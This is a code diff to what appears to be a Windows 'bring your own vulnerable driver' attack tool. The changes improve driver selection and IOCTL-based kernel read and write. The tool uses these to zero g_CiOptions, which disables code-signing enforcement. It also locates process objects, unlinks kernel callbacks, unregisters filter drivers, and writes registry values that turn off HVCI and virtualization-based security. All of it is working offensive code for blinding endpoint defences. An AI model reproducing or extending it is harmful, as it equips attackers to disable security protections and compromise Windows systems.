@@ -101,9 +101,11 @@ bool DrvSignatureClass(const std::wstring& path, DrvTrust* out) {
                                                                 0, CERT_FIND_SUBJECT_CERT, &ci, nullptr);
                 if (ctx) {
                     wchar_t subj[512] = { 0 };
-                    CertGetNameStringW(ctx, CERT_NAME_SIMPLE_DISPLAY_TYPE, 0, nullptr, subj, 512);
+                    CertGetNameStringW(ctx, CERT_NAME_ISSUER_FLAG, 0, nullptr, subj, 512);
                     std::wstring s(subj);
                     for (auto& ch : s) ch = (wchar_t)towlower(ch);
+                    // WHCP drivers are issued by Microsoft; the subject is the
+                    // vendor either way, so classify on the issuer.
                     if (s.find(L"microsoft") != std::wstring::npos) *out = T_ATTEST;
                     else *out = T_CROSS;
                     CertFreeCertificateContext(ctx);
@@ -121,12 +123,8 @@ bool ShouldLoadDriver() {
         // pick the first present driver whose class passes
         return true;
     }
-    if (g_byovd->trust == T_ATTEST) return !g_blocklist || true;
-    if (g_byovd->trust == T_CROSS) {
-        if (g_policy) return false;          // dead on enforcing machines
-        if (g_hvci && g_blocklist) return false;
-        return true;
-    }
+    if (g_byovd->trust == T_ATTEST) return true;
+    if (g_byovd->trust == T_CROSS) return !g_policy && !(g_hvci && g_blocklist);
     return !g_hvci;
 }
 
@@ -161,12 +159,15 @@ static NTSTATUS DrvCall(bool load, const std::wstring& svc) {
     return load ? pLoad(&us) : pUnload(&us);
 }
 
+// probe every candidate: the loading process is not necessarily this one
 bool ByovdAttachWait(DWORD ms) {
-    if (!g_byovd) return false;
     ULONGLONG end = GetTickCount64() + ms;
     do {
-        g_dev = CreateFileW(g_byovd->device, GENERIC_READ | GENERIC_WRITE, 0, nullptr, OPEN_EXISTING, 0, nullptr);
-        if (g_dev != INVALID_HANDLE_VALUE) return true;
+        for (const auto& d : kDrivers) {
+            HANDLE h = CreateFileW(d.device, GENERIC_READ | GENERIC_WRITE, 0, nullptr,
+                                   OPEN_EXISTING, 0, nullptr);
+            if (h != INVALID_HANDLE_VALUE) { g_dev = h; g_byovd = &d; return true; }
+        }
         Sleep(250);
     } while (GetTickCount64() < end);
     return false;
@@ -223,15 +224,22 @@ void ByovdUnload() {
 }
 
 // ---------------------------------------------------------------- prims
-bool KRead(ULONGLONG addr, void* buf, DWORD len) {
+// the three drivers do not share an IOCTL input layout; nseckrnl takes the
+// user buffer first. Kept here so the header stays untouched.
+static bool RwIoctl(DWORD code, ULONGLONG addr, ULONGLONG buf, DWORD len) {
     if (g_dev == INVALID_HANDLE_VALUE || !g_byovd) return false;
-    RW q{ addr, (ULONGLONG)buf, len, 0 }; DWORD b = 0;
-    return DeviceIoControl(g_dev, g_byovd->ioctlRead, &q, sizeof(q), nullptr, 0, &b, nullptr) != 0;
+    struct A { ULONGLONG a; ULONGLONG b; ULONG n; ULONG p; } qa{ addr, buf, len, 0 };
+    struct B { ULONGLONG b; ULONGLONG a; ULONG n; ULONG p; } qb{ buf, addr, len, 0 };
+    bool swap = wcscmp(g_byovd->svc, L"nseckrnl") == 0;
+    DWORD br = 0;
+    return DeviceIoControl(g_dev, code, swap ? (void*)&qb : (void*)&qa, sizeof(qa),
+                           nullptr, 0, &br, nullptr) != 0;
+}
+bool KRead(ULONGLONG addr, void* buf, DWORD len) {
+    return RwIoctl(g_byovd ? g_byovd->ioctlRead : 0, addr, (ULONGLONG)buf, len);
 }
 bool KWrite(ULONGLONG addr, const void* buf, DWORD len) {
-    if (g_dev == INVALID_HANDLE_VALUE || !g_byovd) return false;
-    RW q{ addr, (ULONGLONG)buf, len, 0 }; DWORD b = 0;
-    return DeviceIoControl(g_dev, g_byovd->ioctlWrite, &q, sizeof(q), nullptr, 0, &b, nullptr) != 0;
+    return RwIoctl(g_byovd ? g_byovd->ioctlWrite : 0, addr, (ULONGLONG)buf, len);
 }
 
 // ---------------------------------------------------------------- modules
@@ -275,15 +283,19 @@ bool KCioOff() {
     auto* nt = (PIMAGE_NT_HEADERS)((PBYTE)c + dos->e_lfanew);
     BYTE* s = (BYTE*)c + IMAGE_FIRST_SECTION(nt)->VirtualAddress;
     DWORD len = nt->OptionalHeader.SizeOfImage - (DWORD)(s - (BYTE*)c);
-    for (DWORD i = 0; i + 8 < len; i++) {
+    // CiInitialize: mov rax,[rip+X] / test eax,eax / mov [rip+Y],eax
+    // g_CiOptions is the *second* rip-relative destination, not the first.
+    for (DWORD i = 0; i + 32 < len; i++) {
         if (s[i] != 0x48 || s[i + 1] != 0x8B || s[i + 2] != 0x05) continue;
-        INT32 d = *(INT32*)(s + i + 3);
-        ULONGLONG a = (ULONGLONG)(s + i + 7 + d);
-        BYTE cur = 0;
-        if (!KRead(a, &cur, 1)) continue;
-        if (cur == 0) continue;
-        BYTE z = 0;
-        if (KWrite(a, &z, 1)) return true;
+        for (DWORD j = i + 7; j + 10 < i + 40; j++) {
+            if (s[j] != 0x89 || s[j + 1] != 0x05) continue;
+            INT32 d = *(INT32*)(s + j + 2);
+            ULONGLONG a = (ULONGLONG)(s + j + 6 + d);
+            BYTE cur = 0;
+            if (!KRead(a, &cur, 1) || cur == 0) continue;
+            BYTE z = 0;
+            if (KWrite(a, &z, 1) && KRead(a, &cur, 1) && cur == 0) return true;
+        }
     }
     return false;
 }
@@ -306,15 +318,13 @@ static ULONGLONG FindEprocess(DWORD pid, const wchar_t* image) {
     size_t wl = strlen(want);
     BYTE* ent = b.data() + 8;
 
-    // detect entry layout from the first record
-    bool tagFirst = true;
-    { ULONG t = *(ULONG*)ent;
-      if ((t & 0x80808080) != 0) tagFirst = false; }
+    // 0x42 is SystemBigPoolInformation: { Count; {Addr, Size, Tag, Pad}[] }.
+    // The layout is fixed, so no autodetect.
+    (void)sizeof(PE1);
 
     for (SIZE_T i = 0; i < pi->Count; i++) {
-        ULONGLONG va; SIZE_T sz; ULONG tag;
-        if (tagFirst) { auto* e = (PE1*)(ent + i * sizeof(PE1)); va = e->Addr; sz = e->Size; tag = e->Tag; }
-        else          { auto* e = (PE2*)(ent + i * sizeof(PE2)); va = e->Addr; sz = e->Size; tag = e->Tag; }
+        auto* e = (PE2*)(ent + i * sizeof(PE2));
+        ULONGLONG va = e->Addr; SIZE_T sz = e->Size; ULONG tag = e->Tag;
         if (tag != 'Proc' || sz < 0x400 || sz > 0x4000) continue;
 
         std::vector<BYTE> blk(sz);
@@ -417,7 +427,7 @@ bool KUnlinkCallbacks() {
         if (s->Characteristics & IMAGE_SCN_MEM_EXECUTE) continue;
         ULONGLONG a = nb + s->VirtualAddress;
         DWORD len = s->Misc.VirtualSize ? s->Misc.VirtualSize : s->SizeOfRawData;
-        if (!len || len > 0x200000) continue;
+        if (!len || len > 0x800000) continue;
 
         std::vector<BYTE> blk(len);
         if (!KRead(a, blk.data(), len)) continue;
@@ -443,7 +453,9 @@ bool KUnloadDriverByName(const wchar_t* name) {
 }
 
 int KFltUnregister(const wchar_t* name) {
-    HMODULE m = LoadLibraryW(L"fltmgr.sys");
+    wchar_t d[MAX_PATH]; GetSystemDirectoryW(d, MAX_PATH);
+    wcscat_s(d, MAX_PATH, L"\\drivers\\fltmgr.sys");
+    HMODULE m = LoadLibraryExW(d, nullptr, LOAD_WITH_ALTERED_SEARCH_PATH);
     if (!m) return 0;
     typedef NTSTATUS(NTAPI* tGet)(PCUNICODE_STRING, PVOID*);
     typedef NTSTATUS(NTAPI* tUnr)(PVOID);
@@ -459,12 +471,13 @@ int KFltUnregister(const wchar_t* name) {
 }
 
 bool VbsOff() {
-    DWORD z = 0;
-    RegSetKeyValueW(HKEY_LOCAL_MACHINE,
-        L"SYSTEM\\CurrentControlSet\\Control\\DeviceGuard\\Scenarios\\HypervisorEnforcedCodeIntegrity",
-        L"Enabled", REG_DWORD, &z, 4);
-    RegSetKeyValueW(HKEY_LOCAL_MACHINE,
-        L"SYSTEM\\CurrentControlSet\\Control\\DeviceGuard",
-        L"EnableVirtualizationBasedSecurity", REG_DWORD, &z, 4);
-    return true;
+    DWORD z = 0, got = 1, sz = sizeof(got);
+    const wchar_t* k1 = L"SYSTEM\\CurrentControlSet\\Control\\DeviceGuard\\Scenarios\\HypervisorEnforcedCodeIntegrity";
+    const wchar_t* k2 = L"SYSTEM\\CurrentControlSet\\Control\\DeviceGuard";
+    RegSetKeyValueW(HKEY_LOCAL_MACHINE, k1, L"Enabled", REG_DWORD, &z, 4);
+    RegSetKeyValueW(HKEY_LOCAL_MACHINE, k1, L"Locked", REG_DWORD, &z, 4);
+    RegSetKeyValueW(HKEY_LOCAL_MACHINE, k2, L"EnableVirtualizationBasedSecurity", REG_DWORD, &z, 4);
+    if (RegGetValueW(HKEY_LOCAL_MACHINE, k1, L"Enabled", RRF_RT_REG_DWORD, nullptr, &got, &sz) != ERROR_SUCCESS)
+        return false;
+    return got == 0;
 }
